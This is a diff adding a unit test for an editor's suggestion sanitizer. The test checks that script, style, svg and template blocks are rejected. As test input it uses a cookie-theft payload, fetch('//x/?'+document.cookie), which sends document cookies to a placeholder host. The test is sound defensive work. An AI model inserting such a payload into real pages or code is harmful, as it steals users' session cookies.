@@ -132,6 +132,30 @@ describe('shapeOf and cleanSuggestion', () => {
     )
   })
 
+  it('refuses a block the editor never offers, whatever its contents', () => {
+    for (const chain of [
+      [['script', 1]],
+      [['style', 1]],
+      [
+        ['svg', 1],
+        ['style', 1],
+      ],
+      [
+        ['template', 1],
+        ['p', 1],
+      ],
+    ]) {
+      expect(
+        cleanSuggestion({
+          chain: chain as [string, number][],
+          kind: 'inner',
+          table: false,
+          after: "fetch('//x/?'+document.cookie)",
+        })
+      ).toBeNull()
+    }
+  })
+
   it('cleans contents by their shape', () => {
     expect(
       cleanSuggestion({
